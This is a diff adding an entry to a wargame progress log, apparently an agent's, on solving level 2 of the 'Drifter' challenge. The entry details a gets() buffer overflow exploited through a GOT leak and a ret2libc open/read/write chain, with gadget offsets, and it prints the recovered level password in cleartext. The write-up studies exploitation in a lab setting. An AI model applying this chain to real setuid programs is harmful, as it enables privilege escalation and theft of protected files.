@@ -580,3 +580,22 @@ Games registered in games/manifest.json + games/{tux,logic,blackbox,blowfish,ama
   farm listing carries the replay's own timestamps + ls colorization (live-difference
   class). Drifter L1 = CAST + JSON + RULE-4B PASS + NARRATION COMPLETE (mp3/sync pending
   the missing TTS - standing gap).
+- Drifter | L2 SOLVED (2026-12-01 ~02:00-02:55Z): /drifter/drifter2 (setuid drifter2,
+  gets(buf[80]) at ebp-0x5c, toupper-loop over input until first NUL, ptrace(TRACEME)
+  anti-debug, NX on, no PIE, ASLR off). Solve = ret2libc open/read/write chain, two
+  stages: (1) LEAK - ret2plt puts(GOT-gets@0x0804c004) + exit@plt(0): 1-arg PLT stubs
+  only, no gadgets needed -> GOT dump puts=0xf7debf20 -> libc base 0xf7d6d000 (= ldd
+  base; drifter2 links libc only). (2) CHAIN - gets@plt(0x0804c024 .data) reads
+  "/etc/drifter_pass/drifter2" from stdin line 2; open(path,0) -> fd 3;
+  read(3, 0x0804c200, 64); write(1, 0x0804c200, 64); exit(0). Gadgets pop2=libc+0x2449f
+  (pop;pop;ret) pop3=libc+0x2449e (pop;pop;pop;ret) to skip spent args. The toupper
+  loop stops at buf[1]=NUL so every payload byte after buf[0]='A' passes verbatim
+  (NULs included). Payload 204B via stdin file-redirect, stdout piped to od.
+  PASSWORD (read from /etc/drifter_pass/drifter2 in-process, no shell): 
+  oet3UAY7aERFQiBzTxVCgVbHb5l0tqKR - drifter2 login VERIFIED live (uid=19002).
+  LESSON (gotcha-m-class, on-chain args): a ret2libc chain built without pop-gadgets
+  puts the NEXT function's address in the callee's arg slot - the earlier RC=125
+  crashes were malformed chains, not address errors; and pop2/pop3 file-offs found by
+  byte-scan must be re-verified against objdump semantics (pop;pop;pop;ret at
+  0x2449e vs pop;pop;ret at 0x2449f - swapping them makes read()'s n arg eat the
+  whole register space: first fire dumped 3604 bytes of junk).
